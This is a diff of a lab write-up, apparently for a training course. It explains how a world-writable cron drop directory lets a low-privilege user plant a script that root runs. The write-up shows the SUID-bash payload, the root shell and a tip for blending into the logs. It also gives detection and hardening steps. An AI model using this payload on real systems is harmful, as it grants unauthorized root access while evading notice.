@@ -1,315 +1,309 @@
-# C02 · Station C — The Writable Drop Directory
+# C02 · Station C — Writable Drop Directory · ★★☆☆
 
-> **Chapter 02 · "The 60-Second Window"** · Station C of 5 · Difficulty ★★☆☆
-> **Host:** `hollow-backup-01` · **Foothold:** `labuser1 : password123` · **Goal:** read `/root/flag.txt`
+> **Chapter:** [[Chapter-02-Overview]] · **Previous:** [[C02-Station-B-Writable-Sourced-Config]]
+> **Host:** `hollow-backup-01` · **Target:** `/opt/jobs/` (directory root's cron reads every minute)
+> **In one line:** Root's cron runs every `*.sh` it finds in `/opt/jobs/`, and that directory is `0777` — so we drop a new script in next to the real one and root runs it for us.
 
-Station A taught you that if a root cron script is world-writable, you win by editing the script. Station C teaches a sharper lesson: **you don't need to edit a single file to pwn a directory full of them.** You just need the directory itself to be writable.
+> **Jargon kit — skim this once:**
+> - **Drop directory** — a folder a program periodically scans and acts on. Classic examples: `/etc/cron.hourly/` (cron runs each script), `/etc/sudoers.d/` (sudo reads each file), `/etc/profile.d/` (every login shell sources each file), `/etc/ld.so.conf.d/` (the dynamic linker reads each file). Trust lives in the directory's permissions.
+> - **Glob** — characters like `*`, `?`, `[a-z]` the **shell** expands into a list of filenames before launching the command. `/opt/jobs/*.sh` matches every file in `/opt/jobs/` whose name ends in `.sh`.
+> - **Directory write bit vs file write bit** — two independent rules. Write on a *file* lets you edit its contents. Write on a *directory* lets you **create, delete, or rename entries** inside it — it says nothing about editing the files already there.
+> - **Sticky bit** — the extra `1` in a mode like `1777` (which `/tmp` has). Any user can still create files, but only the file's owner can delete or rename them. `/opt/jobs/` does **not** have it, so any user could also delete `00-heartbeat.sh`.
 
-If you haven't done it yet, start with [[Chapter-02-Overview]]. The deep dive on *why* the SUID-bash payload works lives in [[C01-Station-A-GTFOBins-find]] (payload mechanics) and [[C02-Station-A-Writable-Cron-Script]] (first use in a cron context).
+Station A ([[C02-Station-A-Writable-Cron-Script]]) taught you that if the root cron script is world-writable, you win by editing it. Station C sharpens that lesson: **you don't need to edit a single file to pwn a directory full of locked ones — you just need the directory itself to be writable.**
 
 ---
 
-## 1. Mission brief (in-world)
+## 1. Mission brief
 
-The nightly "maintenance jobs" box drops scripts in `/opt/jobs/` and runs them every minute as root — a classic pattern lifted from `/etc/cron.hourly`. Someone left that drop directory wide open for "convenience" during an incident and never put it back. Walk into the opening, drop a job of your own, and let root's own scheduler run it for you.
+Hollow's "maintenance" box drops helper scripts in `/opt/jobs/` and runs them once a minute as root — the same pattern as `/etc/cron.hourly/`. Someone opened the drop dir "just for ten minutes during an incident" and never locked it back. Walk into the opening, drop a job of your own, let root's scheduler run it.
 
 ---
 
 ## 2. Recon
 
-You're `labuser1`. Start by asking the two questions every cron-privesc target gets: **what runs on a schedule, and does anything it touch me own write access to?**
+You're `labuser1`. The two questions that break every cron target: **what runs on a schedule, and does anything it touches land in a path I can write?**
 
 ```bash
-cat /etc/cron.d/rtr-jobs
-```
-
-Expected output:
-
-```text
+labuser1@target-cron:~$ cat /etc/cron.d/rtr-jobs
 * * * * * root /usr/local/sbin/run-jobs.sh
 ```
 
-The five time fields `* * * * *` are **minute · hour · day-of-month · month · day-of-week**; each `*` means "every," so the job fires every minute, forever. The sixth field, `root`, is the one that matters — `/etc/cron.d/*` and `/etc/crontab` entries carry an explicit **user** column, and this one is `root`. The last field is the command.
-
-The entry file itself is fine. Prove it:
+Five `*` fields = **minute · hour · day-of-month · month · day-of-week**, each `*` meaning "every" — so this fires every minute, forever. The sixth field (`root`) is the user — files in `/etc/cron.d/` and `/etc/crontab` carry an explicit user column, unlike per-user crontabs. The last field is the command.
 
 ```bash
-ls -la /etc/cron.d/rtr-jobs
+labuser1@target-cron:~$ ls -la /etc/cron.d/rtr-jobs
+-rw-r--r-- 1 root root 43 Jan  1 12:00 /etc/cron.d/rtr-jobs
 ```
 
-```text
--rw-r--r-- 1 root root 42 Jan  1 12:00 /etc/cron.d/rtr-jobs
-```
-
-`-l` is long listing (perms, owner, group, size, mtime); `-a` includes dotfiles (habit).
-
-The entry is `-rw-r--r--` (0644), root-owned — can't touch it. So the bug isn't the schedule; it's downstream. Follow the command.
+`0644`, root-owned — can't touch it. The schedule is locked; follow what it runs.
 
 ```bash
-cat /usr/local/sbin/run-jobs.sh
-```
-
-```text
+labuser1@target-cron:~$ cat /usr/local/sbin/run-jobs.sh
 #!/bin/bash
 # run every maintenance job in the drop dir, as root
 for s in /opt/jobs/*.sh; do [ -r "$s" ] && /bin/bash "$s"; done
 ```
 
-Read that script like a defender. Line by line:
+Line by line:
 
-- `for s in /opt/jobs/*.sh; do ... done` — the shell **globs** `/opt/jobs/*.sh` and loops over the matches.
-- `[ -r "$s" ]` — is `$s` readable by the effective user (here, root)? Almost always true.
-- `/bin/bash "$s"` — execute the matched file with bash. **This is root's shell interpreting someone else's file.**
+- `for s in /opt/jobs/*.sh` — the **shell** expands `/opt/jobs/*.sh` into a sorted list of matching filenames and loops over them.
+- `[ -r "$s" ]` — is `$s` readable by the user running the script? For root, almost always yes.
+- `/bin/bash "$s"` — execute each file with bash. **This is root's shell running someone else's file.**
 
-Check the runner's own perms:
-
-```bash
-ls -la /usr/local/sbin/run-jobs.sh
-```
-
-```text
--rwxr-xr-x 1 root root 108 Jan  1 12:00 /usr/local/sbin/run-jobs.sh
-```
-
-`0755`, root-owned — locked. The surface keeps shrinking: schedule is tight, runner is tight, but the runner **reaches out to a directory**. Check it.
+Check the runner itself:
 
 ```bash
-ls -ld /opt/jobs
+labuser1@target-cron:~$ ls -la /usr/local/sbin/run-jobs.sh
+-rwxr-xr-x 1 root root 129 Jan  1 12:00 /usr/local/sbin/run-jobs.sh
 ```
 
-```text
+`0755`, root-owned — also locked. Schedule and runner are both tight. But the runner **reaches into a directory**. Check that directory specifically:
+
+```bash
+labuser1@target-cron:~$ ls -ld /opt/jobs
 drwxrwxrwx 2 root root 4096 Jan  1 12:00 /opt/jobs
 ```
 
-`-d` is essential here — it shows the directory **itself**, not its contents. The leading `d` in the output says "directory," then nine mode bits: `rwxrwxrwx` = `0777`. **Every triplet is read + write + execute.** Group and other (which includes you) can write to this directory. That `w` is the bug.
-
-While you're at it, enumerate what's already in there:
+`-d` on `ls` is essential — without it, `ls` shows the directory's *contents*; with it, you see the directory **itself**. The leading `d` says "directory," then nine mode bits: `rwxrwxrwx` = `0777`. Every triplet is read + write + execute, so group *and* other (which includes `labuser1`) can write here. **That `w` for "other" is the bug.**
 
 ```bash
-ls -la /opt/jobs
-```
-
-```text
+labuser1@target-cron:~$ ls -la /opt/jobs
 total 12
-drwxrwxrwx 2 root root 4096 Jan  1 12:00 .
-drwxr-xr-x 1 root root 4096 Jan  1 12:00 ..
--rwxr-xr-x 1 root root   23 Jan  1 12:00 00-heartbeat.sh
+drwxrwxrwx 2 root     root     4096 Jan  1 12:00 .
+drwxr-xr-x 1 root     root     4096 Jan  1 12:00 ..
+-rwxr-xr-x 1 root     root       24 Jan  1 12:00 00-heartbeat.sh
 ```
 
-A single perfectly-locked `00-heartbeat.sh`. You can't modify it (`-rwxr-xr-x` plus root ownership). But you can add new files next to it, because the **containing directory** is `0777`.
-
-That is the whole point of Station C:
-
-> **Directory perms and file perms are two independent rule sets.** The write bit on a *directory* is permission to **create / delete / rename entries** inside it — not permission to edit the files already there. On a `0777` directory full of `0644` root-owned files, every one of those files is "unmodifiable" and yet the directory is wide open for new arrivals.
+One perfectly-locked `00-heartbeat.sh`. You can't modify it (`0755`, root-owned) — the *file* refuses writes. But the *directory* around it is `0777`, and that bit is the **permission to create, delete, and rename entries** inside. So the file next to `00-heartbeat.sh` can be anything you want it to be.
 
 ---
 
-## 3. The flaw (one sentence)
+## 3. The flaw
 
-The runner `/usr/local/sbin/run-jobs.sh` executes `/bin/bash` on every `*.sh` it finds inside the `0777` `/opt/jobs/` directory, so anything you drop there runs as root within 60 seconds.
+`/usr/local/sbin/run-jobs.sh` runs `/bin/bash` on every `*.sh` under `/opt/jobs/`, and `/opt/jobs/` is mode `0777`. Any user can drop a new `.sh` there, and the next minute's cron tick executes it as root.
 
 ---
 
-## 4. The exploit
+## 4. The exploit — see it first
 
-Three steps: **plant**, **wait**, **collect**.
+### The flow
 
-### Step 1 — plant the job
+```mermaid
+flowchart LR
+    A["<b>labuser1</b> writes<br/>/opt/jobs/zz-pwn.sh<br/>(SUID-bash payload)"] --> B["<b>cron fires</b><br/>run-jobs.sh (as root)"]
+    B --> C{"<b>bash</b> expands<br/><b>/opt/jobs/*.sh</b> into argv:<br/>00-heartbeat.sh<br/>zz-pwn.sh"}
+    C -->|"loop iteration 2"| D["<b>/bin/bash /opt/jobs/zz-pwn.sh</b><br/>(runs as root)"]
+    D --> E["cp /bin/bash /tmp/rootbash<br/>chmod 6777 /tmp/rootbash"]
+    E -->|"artefact survives<br/>after the cron job exits"| F["<b>labuser1</b>: /tmp/rootbash -p"]
+    F --> G["<b>root shell</b><br/>cat /root/flag.txt"]
+    style A fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
+    style C fill:#f39c12,stroke:#f1c40f,stroke-width:3px,color:#ffffff
+    style G fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
+```
 
-Write a new shell script into `/opt/jobs/`. The payload is the classic SUID-bash primitive (same move used in [[C02-Station-A-Writable-Cron-Script]] and everywhere in Chapter 01 — see [[C01-Station-A-GTFOBins-find]] for the full mechanic). Short version: when root creates a copy of `/bin/bash` and sets the SUID bit, that copy will spawn with `euid=0` for any user who executes it, as long as you pass `-p` so bash doesn't drop privileges.
-
-Use a **heredoc** so bash doesn't quote-eat your `$` signs. The `'EOF'` with single quotes around the delimiter is the key detail — it tells bash **not** to expand variables inside the heredoc, so what you write is what lands in the file:
+### Before / after
 
 ```bash
+# BEFORE — one file, root-owned
+labuser1@target-cron:~$ ls -la /opt/jobs
+drwxrwxrwx 2 root     root     4096 ... .
+drwxr-xr-x 1 root     root     4096 ... ..
+-rwxr-xr-x 1 root     root       24 ... 00-heartbeat.sh
+
+# AFTER planting the payload — YOUR file sits next to root's, inside the same dir
+labuser1@target-cron:~$ ls -la /opt/jobs
+drwxrwxrwx 2 root     root     4096 ... .
+drwxr-xr-x 1 root     root     4096 ... ..
+-rwxr-xr-x 1 root     root       24 ... 00-heartbeat.sh
+-rwxr-xr-x 1 labuser1 labuser1   67 ... zz-pwn.sh      ← YOU own this one
+```
+
+Look at the owner column: `00-heartbeat.sh` is root's; `zz-pwn.sh` is yours. You never modified root's file. You added a sibling next to it, and that was enough.
+
+### One-line mechanic
+
+**Directory write = create/delete/rename entries. A glob that expands over a writable directory is "run any script the attacker drops as the privileged user."**
+
+### Full commands
+
+```bash
+# Drop a new .sh that root's cron will pick up on the next tick.
+# Payload = the SUID-bash primitive — see [[C02-Station-A-Writable-Cron-Script]] §4 for the deep-dive.
 cat > /opt/jobs/zz-pwn.sh <<'EOF'
 #!/bin/bash
 cp /bin/bash /tmp/rootbash && chmod 6777 /tmp/rootbash
 EOF
-```
-
-Line by line:
-
-- `cat > /opt/jobs/zz-pwn.sh` — redirect stdout of `cat` into a new file; `>` truncates and writes.
-- `<<'EOF'` — open a heredoc; the single-quoted `EOF` disables variable expansion.
-- `cp /bin/bash /tmp/rootbash` — make a root-owned copy of bash in a world-readable place.
-- `chmod 6777 /tmp/rootbash` — leading `6` sets **SUID (4) + SGID (2)**; `777` is `rwx` for everyone. SUID means "run as the file's owner (root) regardless of who launched it."
-- `EOF` — close the heredoc.
-
-Name it `zz-pwn.sh` for a reason: `*.sh` sorts alphabetically, `zz-` lands at the end, and `00-heartbeat.sh` still runs normally so nothing looks obviously wrong in logs. Optionally match the existing file's mode so a casual `ls` doesn't stand out — the runner uses `/bin/bash "$s"` so `+x` isn't required, but it's good hygiene:
-
-```bash
 chmod +x /opt/jobs/zz-pwn.sh
-ls -la /opt/jobs/zz-pwn.sh
 ```
 
-```text
--rwxr-xr-x 1 labuser1 labuser1 71 Jan  1 12:00 /opt/jobs/zz-pwn.sh
-```
+Why each piece:
 
-Owned by you, world-readable (so `[ -r "$s" ]` passes), ending in `.sh` (so the glob picks it up).
+| Piece | Why |
+|---|---|
+| `cat > FILE <<'EOF' … EOF` | heredoc. The **single-quoted** `'EOF'` tells bash **not** to expand `$` or backticks inside the body, so a literal `$PATH` lands as `$PATH`, not its value. |
+| name prefix `zz-` | `*.sh` sorts alphabetically; `zz-` lands at the end of argv, so `00-heartbeat.sh` still runs first and nothing looks out of order in logs. |
+| `cp /bin/bash /tmp/rootbash` | make a copy of bash somewhere world-readable. Because *root* runs this line (via cron), the copy is owned by root. |
+| `chmod 6777 /tmp/rootbash` | leading `6` = SUID (4) + SGID (2); `777` = `rwx` for everyone. **SUID means "run as the file's owner, regardless of who launches it."** |
+| `chmod +x` on the dropped script | not strictly required — the runner uses `/bin/bash "$s"`, which doesn't need the file executable — but matching `00-heartbeat.sh`'s mode is good hygiene. |
 
-### Step 2 — wait
+### Verify and collect
 
 ```bash
-# Watch the clock. The job fires on the top of every minute.
-date
-```
+# wait up to 60s for the next tick
+labuser1@target-cron:~$ date; sleep 65; date
 
-Up to 60 seconds. If this is `:59`, you'll be root in 1s; if it's `:01`, it's a full 59s. No action needed from you.
-
-### Step 3 — collect
-
-Once the tick passes, verify the payload ran:
-
-```bash
-ls -la /tmp/rootbash
-```
-
-```text
+# check the SUID-bash landed
+labuser1@target-cron:~$ ls -la /tmp/rootbash
 -rwsrwsrwx 1 root root 1446024 Jan  1 12:01 /tmp/rootbash
 ```
 
-The `s` in `-rwsrwsrwx` (positions 4 and 7) is the SUID and SGID bit showing up where the `x` normally sits. Owner is `root`. Now take the shell:
+The `s` in positions 4 and 7 is the SUID and SGID bit showing up where the `x` normally sits. Owner is `root`. Take the shell:
 
 ```bash
-/tmp/rootbash -p
+labuser1@target-cron:~$ /tmp/rootbash -p
+rootbash-5.2# id
+uid=1001(labuser1) gid=1001(labuser1) euid=0(root) egid=0(root) groups=0(root),1001(labuser1)
+rootbash-5.2# cat /root/flag.txt
+R2R{cr0n_runs_what_you_can_wr1te_m1nd_the_perms}
 ```
 
-- `-p` — **preserve privileges**. Without it, bash notices `euid != uid` on startup and drops `euid` back to `uid` as a safety measure. `-p` disables that, leaving you with `euid=0`.
-
-Prove it, read the flag, and you're done:
-
-```bash
-id
-# uid=1000(labuser1) gid=1000(labuser1) euid=0(root) groups=...
-cat /root/flag.txt
-# R2R{cr0n_runs_what_you_can_wr1te_m1nd_the_perms}
-```
+`-p` is non-negotiable. Without it, bash notices `euid != uid` on startup and demotes `euid` back to `uid` as a safety measure. `-p` disables that check. Full deep-dive in [[C02-Station-A-Writable-Cron-Script]] §4.
 
 ---
 
-## 5. Why it works (the mechanic)
+## 5. Why it works
 
-The chain in one line: **writable directory → attacker drops file → root cron's glob picks it up → root bash executes it → SUID bash copy → interactive root shell.**
+**One-line mechanic:** The trust boundary is the **directory**, not any file inside it. The glob `/opt/jobs/*.sh` iterates whatever is actually present at tick time — root doesn't maintain a whitelist of trusted scripts, just a filesystem query.
 
-The trust boundary here is the **directory**, not any file inside it. The author of `run-jobs.sh` thought "I'll only put trusted scripts in `/opt/jobs/`." The permissions they shipped, though, say "anyone can put anything in `/opt/jobs/`." The glob doesn't care which of those statements was intended; it iterates whatever is actually there.
+Three facts have to be true:
 
-Timeline of a successful exploit:
+1. **Directory write ≠ file write.** `0777` on `/opt/jobs/` lets you *add* and *delete* entries (create `zz-pwn.sh`, rename `00-heartbeat.sh`, etc.). The existing root-owned `0755` file is still unmodifiable — and it doesn't matter, because you don't need to modify it.
+2. **The glob picks up new files.** `for s in /opt/jobs/*.sh` is re-evaluated on every cron tick, not a one-shot list captured at script-creation time. Whatever matches `*.sh` *now* runs now.
+3. **The payload's side effect outlives the cron job.** `/tmp/rootbash` with the SUID bit is still there after the one-minute root process exits, and the kernel honors SUID whenever any user `exec`s it later.
 
-| Time | Who | What |
-|------|-----|------|
-| T=0 | `labuser1` (you) | heredoc-writes `/opt/jobs/zz-pwn.sh` with the SUID-bash payload |
-| T<60s | `cron` daemon | wakes at the next minute boundary, reads `/etc/cron.d/rtr-jobs`, forks a job as uid=0 |
-| T<60s | `/usr/local/sbin/run-jobs.sh` (root) | shell expands `/opt/jobs/*.sh` to `00-heartbeat.sh zz-pwn.sh`, loops |
-| T<60s | `/bin/bash /opt/jobs/zz-pwn.sh` (root) | `cp /bin/bash /tmp/rootbash; chmod 6777 /tmp/rootbash` — creates SUID-bash |
-| T<60s | cron job exits | artefact `/tmp/rootbash` persists; root process ends |
-| T=now | `labuser1` (you) | `/tmp/rootbash -p` → kernel honors SUID, bash keeps `euid=0` |
-| T=now | `rootbash` | you have a shell as euid=0; `cat /root/flag.txt` works |
+Break any one of these and the station is hardened — see §8.
 
-Three facts have to be true for the exploit to land: (1) a root process executes code from a path you can write, (2) the glob includes **new** files, not just a hardcoded whitelist, and (3) the payload leaves a **persistent** side effect (SUID bash) that outlives the cron job. Break any one of them and the station is hardened — see §8.
+### Timeline
+
+| T | Who | What |
+|:-:|---|---|
+| 0 | labuser1 | heredoc-writes `/opt/jobs/zz-pwn.sh` with the SUID-bash payload |
+| 0–60s | cron daemon | sleeps until the next minute boundary |
+| 60s | cron → root/bash | reads `/etc/cron.d/rtr-jobs`, forks `run-jobs.sh` as uid=0 |
+| 60s | root/run-jobs.sh | shell expands `/opt/jobs/*.sh` → `00-heartbeat.sh zz-pwn.sh`, loops |
+| 60s | root/bash | runs `/bin/bash /opt/jobs/zz-pwn.sh`; creates `/tmp/rootbash` mode 6777 |
+| 60s | cron job exits | `/tmp/rootbash` persists; the root process ends |
+| 61s | labuser1 | `/tmp/rootbash -p` → kernel honors SUID, bash keeps `euid=0` |
+| 61s | rootbash | you have a shell as `euid=0`; `cat /root/flag.txt` works |
 
 ---
 
 ## 6. Pitfalls
 
-Common ways a reader stalls, roughly in the order they trip people up:
-
-1. **Appending to someone else's file.** You own the *entry* `/opt/jobs/zz-pwn.sh` because you created it — you do **not** own `00-heartbeat.sh`, and `echo 'payload' >> /opt/jobs/00-heartbeat.sh` will fail with `Permission denied`. The directory write bit lets you add and remove *entries*, not edit other users' files. Create a new file.
-2. **Heredoc with unquoted `EOF` eating your `$` signs.** `<<EOF` (no quotes) tells bash to expand variables inside the body — a literal `$PATH` or `$(whoami)` in your payload will be eaten. Always use `<<'EOF'` for payloads unless you specifically want expansion.
-3. **Forgetting `-p` on the SUID bash.** `/tmp/rootbash` without `-p` drops privileges on startup. `id` will show your original uid and you'll conclude the exploit failed. It didn't — you gave root back. Always `/tmp/rootbash -p`.
-4. **Stale `rootbash` from a previous station + sticky `/tmp`.** If you pwned Station A ten minutes ago, `/tmp/rootbash` already exists and running it today "proves" the *last* exploit. And `/tmp` is mode `1777` — the leading `1` is the sticky bit, which means **only the file's owner (root) can delete it**, so you can't clean up as `labuser1`. Either `rm /tmp/rootbash` from inside your last root shell, or write to a fresh path like `/tmp/rootbash-C`.
-5. **`mkdir` where you meant `cat` — `cp SRC DEST` is directory-aware.** Typo'ing `mkdir /tmp/rootbash` before the cron fires will leave `/tmp/rootbash` as a *directory*, and `cp /bin/bash /tmp/rootbash` then copies bash *into* it as `/tmp/rootbash/bash`, not over it. Your `rootbash -p` will say "is a directory." Not an error, just a surprise — delete the directory (as root!) and try again.
+1. **Trying to edit `00-heartbeat.sh`.** `echo 'payload' >> /opt/jobs/00-heartbeat.sh` returns `Permission denied` — the file is `0755`, owned by root. The directory write bit lets you add/remove entries, not edit someone else's file. **Always create a new file.**
+2. **Heredoc with unquoted `EOF`.** `<<EOF` (no quotes) tells bash to expand variables inside the body. A literal `$PATH` or `$(whoami)` in your payload would be eaten before it lands. Use `<<'EOF'` (quoted) unless you want expansion.
+3. **Forgetting `-p` on `/tmp/rootbash`.** Without `-p`, bash drops privileges on startup and `id` shows `uid=1000`. Easy to conclude the exploit failed — it didn't, you just handed root back. `/tmp/rootbash -p` is mandatory.
+4. **Stale `/tmp/rootbash` from a previous station + sticky `/tmp`.** If you solved Station A ten minutes ago, `/tmp/rootbash` already exists and running it today "proves" the *last* exploit, not this one. `/tmp` is mode `1777` — the leading `1` is the **sticky bit**, which means only the file's owner (root) can delete it. You can't `rm /tmp/rootbash` as `labuser1`. Fix: either `rm /tmp/rootbash` from your previous root shell, or write to a fresh path like `/tmp/rootbash-C`.
+5. **Payload re-fires every minute.** `zz-pwn.sh` stays in `/opt/jobs/` and runs every tick until removed. It's noisy and leaves a lot of auditd signal. After you take the shell, delete it from inside root:
+   ```bash
+   rootbash# rm /opt/jobs/zz-pwn.sh
+   ```
 
 ---
 
-## 7. Blue-team: detect
+## 7. Blue team: detect
 
-Three audit layers: filesystem perms, static review of what cron runs, and runtime auditing.
+Three layers: filesystem perms, static review of what cron runs, runtime audit.
 
 **Find every world-writable directory on the system.**
 
 ```bash
-find / -type d -perm -0002 ! -path '/proc/*' ! -path '/sys/*' 2>/dev/null
+find / -xdev -type d -perm -0002 ! -path '/proc/*' ! -path '/sys/*' 2>/dev/null
 ```
 
 | Flag | What it does |
-|------|--------------|
-| `/` | start from root — scan everything |
+|---|---|
+| `-xdev` | don't cross filesystem boundaries (skip `/proc`, `/sys`, mount points) |
 | `-type d` | match directories only |
-| `-perm -0002` | match any directory where **at least** the "other write" bit is set (the leading `-` means "all these bits present") |
-| `! -path '/proc/*'` | prune `/proc` (full of noise, expected perms) |
-| `! -path '/sys/*'` | prune `/sys` for the same reason |
+| `-perm -0002` | match any directory with **at least** the "other write" bit set (leading `-` = "all these bits present") |
+| `! -path '/proc/*'` / `! -path '/sys/*'` | prune pseudo-filesystems even if `-xdev` missed one |
 | `2>/dev/null` | drop `Permission denied` chatter |
 
-Expected hit for this station:
+Expected hits on this host:
 
-```text
-/opt/jobs
-/opt/data           # Station E
-/opt/maint/bin      # Station D
-/tmp                # legitimately sticky-writable
-/var/tmp            # legitimately sticky-writable
+```
+/opt/jobs            ← Station C
+/opt/data            ← Station E
+/opt/maint/bin       ← Station D
+/tmp                 ← legitimately sticky-writable
+/var/tmp             ← legitimately sticky-writable
 ```
 
-Then **cross-reference** against what cron executes. This one-liner extracts the command field from every active line in `/etc/crontab` and `/etc/cron.d/*`:
+**Cross-reference against what cron executes.** This one-liner extracts the command field from every active line in `/etc/crontab` and `/etc/cron.d/*`:
 
 ```bash
-grep -hE '^[^#]' /etc/crontab /etc/cron.d/* 2>/dev/null | awk '{for (i=6; i<=NF; i++) printf "%s ", $i; print ""}' | sort -u
+grep -hE '^[^#]' /etc/crontab /etc/cron.d/* 2>/dev/null \
+  | awk 'NF>=7 && $1 ~ /^[*0-9,/-]+$/ {for (i=7; i<=NF; i++) printf "%s ", $i; print ""}' \
+  | sort -u
 ```
 
-Each script printed is a root cron entry point. Open each one and look for `source`, `.`, bare command names, and — for Station C — globs over directories:
+Each script printed is a root cron entry point. Open each one and look for globs — this station's signature:
 
 ```bash
-grep -RE '\*\.sh|\*\.py|run-parts|\*.conf' /usr/local/sbin /opt 2>/dev/null
+grep -RE '/\*\.(sh|py|conf)|run-parts' /etc/cron.* /usr/local/sbin /opt 2>/dev/null
 ```
 
-With **auditd**, watch the drop dir for new files:
+**Runtime with auditd:** watch the drop dir for new entries.
 
-```text
+```
 -w /opt/jobs -p wa -k rtr_dropdir
 ```
 
 - `-w /opt/jobs` — watch this path
 - `-p wa` — trigger on **w**rite and **a**ttribute change
-- `-k rtr_dropdir` — tag matching events with this key for `ausearch -k rtr_dropdir`
+- `-k rtr_dropdir` — tag matching events with this key, searchable via `ausearch -k rtr_dropdir`
 
-An `openat` or `creat` by a non-root uid under `/opt/jobs` is almost always malicious here — `00-heartbeat.sh` doesn't re-create itself.
+Any `openat` or `creat` under `/opt/jobs/` by a non-root uid is almost always malicious here — `00-heartbeat.sh` doesn't re-create itself.
 
 ---
 
-## 8. Blue-team: fix
+## 8. Blue team: fix
 
-Restore the directory to root-only write:
+**Immediate — lock the directory:**
 
 ```bash
 chown root:root /opt/jobs
 chmod 0755 /opt/jobs
 ```
 
-- `chown root:root /opt/jobs` — set user and group owner to root. Harmless since it already is, but included for completeness after an incident.
-- `chmod 0755 /opt/jobs` — `rwxr-xr-x`. Owner (root) can add/remove entries; everyone else can only `ls` and `cd` into it.
-
-Confirm:
+`0755` = owner (root) can create/delete entries; everyone else can only `ls` and `cd` in. Confirm:
 
 ```bash
-ls -ld /opt/jobs
-# drwxr-xr-x 2 root root 4096 ... /opt/jobs
+# ls -ld /opt/jobs
+drwxr-xr-x 2 root root 4096 ... /opt/jobs
 ```
 
-Structural hardening, in rough order of impact:
+**Structural**, in rough order of impact:
 
-- **Never let a user-writable directory be executed by a root cron.** If users must submit jobs, land them in a **staging** area and have a separate root process copy vetted scripts into the privileged drop dir.
-- **Make the runner explicit about what it trusts.** Instead of `for s in /opt/jobs/*.sh`, either hardcode the list (`for s in cleanup.sh heartbeat.sh backup.sh`) or require each script to be root-owned: `[ "$(stat -c %U "$s")" = "root" ] || continue`.
-- **Run the cron as a lower-privileged service account.** Station C is a disaster because the cron is `root`. A dedicated `jobs` user caps the blast radius.
+- **Never let a user-writable directory feed a root cron.** If users need to submit jobs, land them in a staging area; have a separate root process copy *vetted* scripts into the privileged drop dir.
+- **Make the runner explicit about what it trusts.** Either hardcode the list, or require each file to be root-owned at runtime:
+  ```bash
+  for s in /opt/jobs/*.sh; do
+    [ "$(stat -c %U "$s")" = "root" ] || continue
+    /bin/bash "$s"
+  done
+  ```
+- **Drop root.** Run the cron under a dedicated service account. Even a mistake this bad is then contained to that account.
 
 ---
 
 ## 9. What you learned
 
-- **Directory write ≠ file write.** A `0777` directory on top of locked files lets an attacker *add* and *delete* entries, not edit them — and for a glob-then-execute pattern, "add" is all it takes. Same class in cron (`/etc/cron.hourly`, `/etc/cron.daily`) and non-cron contexts (`/etc/profile.d`, `/etc/sudoers.d`, `/etc/ld.so.conf.d`, `/etc/apt/sources.list.d`, systemd dropin dirs `/etc/systemd/system/*.d/`).
-- **The trust boundary follows the glob.** When you see `for x in dir/*` in a privileged script, audit **the directory**, not the existing files. Same pattern in `run-parts /etc/cron.hourly` and `include /etc/nginx/conf.d/*.conf`.
-- **"Locked script + writable input" is a bug family.** Station C is a twin of [[C02-Station-B-Writable-Sourced-Config]] (writable config the script sources) and a cousin of [[C02-Station-D-Cron-PATH-Hijack]] (writable dir on the script's `$PATH`). The outer script is always fine; the attacker goes after what the script **reaches for**.
-- **The SUID-bash payload is universal glue.** Any time you can make root run one command, `cp /bin/bash /tmp/rootbash && chmod 6777 /tmp/rootbash` + `/tmp/rootbash -p` turns that single shot into an interactive root shell — see [[SUID-Privesc-Reference]] for the catalog.
-- **Patience is a primitive.** Chapter 01 taught "run the binary now"; Chapter 02 teaches "plant, wait ≤60s, collect." See [[Cron-Privesc-Reference]] for the cheat-sheet across all five stations and [[Blue-Team-Playbook]] for the defender's side.
+- **Directory write ≠ file write.** A `0777` directory on top of locked files lets an attacker *add* and *delete* entries, not edit them — and for a glob-then-execute pattern, "add" is all it takes. The same pattern lives in every drop directory the OS ships: `/etc/cron.hourly/` (cron runs each script via `run-parts`), `/etc/sudoers.d/` (sudo reads each), `/etc/profile.d/` (every login shell sources each), `/etc/ld.so.conf.d/` (the dynamic linker reads each), `/etc/apt/sources.list.d/` (apt reads each), `/etc/systemd/system/*.d/` (systemd merges each dropin).
+- **The trust boundary follows the glob.** When you see `for x in dir/*` in a privileged script, audit **the directory**, not the files currently inside. Same lesson shows up in `run-parts /etc/cron.hourly`, `include /etc/nginx/conf.d/*.conf`, and `Include /etc/ssh/sshd_config.d/*.conf`.
+- **"Locked script + writable input" is a bug family.** Station C is a twin of [[C02-Station-B-Writable-Sourced-Config]] (writable config a locked script sources) and a cousin of [[C02-Station-D-Cron-PATH-Hijack]] (writable dir on the script's `$PATH`). The outer script is always fine; the attacker goes after what the script **reaches for**.
+- **The SUID-bash payload is universal glue.** Any time you can make root run one command, `cp /bin/bash /tmp/rootbash && chmod 6777 /tmp/rootbash` + `/tmp/rootbash -p` turns that single shot into an interactive root shell. [[C02-Station-A-Writable-Cron-Script]] §4 is the canonical deep-dive; [[SUID-Privesc-Reference]] is the catalog.
+- **Patience is a primitive.** Chapter 01 taught "run the binary now"; Chapter 02 teaches "plant, wait ≤60s, collect." [[Cron-Privesc-Reference]] cheat-sheets all five stations; [[Blue-Team-Playbook]] covers the defender's side.
 
-When you've got the flag, head back to [[Chapter-02-Overview]] and try the remaining paths. Each one is a different writable **thing** that root trusts; same lesson, different surface.
+Next: [[C02-Station-D-Cron-PATH-Hijack]] — same chapter, different writable thing. Or head back to [[Chapter-02-Overview]] for the roster.
